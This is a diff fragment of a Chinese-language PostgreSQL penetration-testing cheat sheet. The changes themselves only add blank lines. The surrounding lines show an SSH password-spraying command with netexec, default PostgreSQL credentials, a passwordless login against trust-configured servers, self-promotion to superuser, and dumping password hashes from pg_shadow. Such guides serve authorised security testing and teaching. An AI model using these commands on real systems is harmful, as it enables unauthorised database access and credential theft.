@@ -12,6 +12,7 @@ netexec ssh TARGET -u users.txt -p passwords.txt  # 如果 SSH 也开放
 ```
 
 ### 默认/弱口令
+
 ```
 postgres : postgres
 postgres : (空)
@@ -20,6 +21,7 @@ postgres : admin
 ```
 
 ### 常见认证绕过
+
 ```bash
 # pg_hba.conf 配置为 trust → 无密码连接
 psql -h TARGET -U postgres -w
@@ -76,6 +78,7 @@ SHOW data_directory;
 ## 5. 提权
 
 ### 5.1 从普通用户到 superuser
+
 ```sql
 -- 如果有 ALTER ROLE 权限
 ALTER ROLE current_user WITH SUPERUSER;
@@ -86,6 +89,7 @@ SELECT usename, passwd FROM pg_shadow;
 ```
 
 ### 5.2 从 PostgreSQL 到 OS root
+
 ```bash
 # PostgreSQL 通常以 postgres 用户运行
 # 提权方式取决于 OS：
